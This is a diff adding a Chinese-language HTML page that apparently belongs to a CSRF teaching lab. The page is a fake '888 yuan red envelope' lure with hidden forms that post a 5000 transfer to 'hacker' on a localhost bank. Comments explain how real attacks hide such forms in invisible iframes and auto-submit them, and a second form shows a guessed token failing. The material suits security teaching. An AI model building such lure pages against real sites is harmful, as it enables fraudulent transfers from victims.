@@ -1,0 +1,31 @@
+<!doctype html>
+<html lang="zh">
+<head><meta charset="utf-8"><title>恭喜你获得红包</title><link rel="stylesheet" href="/common.css"></head>
+<body class="evil"><main>
+<h1>恭喜！你获得了一个 888 元红包</h1>
+<p>点击下面的按钮立即领取。</p>
+
+<!--
+  攻击原理：这个表单的 action 指向“别人的”银行网站。
+  浏览器提交表单时，会自动带上 localhost:8000 的 Cookie（如果 SameSite 允许的话），
+  于是银行以为是 alice 本人在转账。
+  真实攻击里，表单会藏在一个看不见的 iframe 里，并且页面一打开就用 JS 自动提交，你连按钮都不用点。
+-->
+<form id="attack1" method="POST" action="http://localhost:8000/bank/transfer">
+  <input type="hidden" name="to" value="hacker">
+  <input type="hidden" name="amount" value="5000">
+  <button>领取红包</button>
+</form>
+
+<h2>再试试攻击安全版</h2>
+<form method="POST" action="http://localhost:8000/bank/transfer-safe">
+  <input type="hidden" name="to" value="hacker">
+  <input type="hidden" name="amount" value="5000">
+  <!-- 攻击者不知道真正的 token，只能瞎填 -->
+  <input type="hidden" name="csrf" value="guess-123">
+  <button>攻击安全版银行</button>
+</form>
+
+<p class="muted">打开 Elements 面板看看这两个表单的源代码。</p>
+<p><a href="http://localhost:8000/">回到练习目录</a></p>
+</main></body></html>
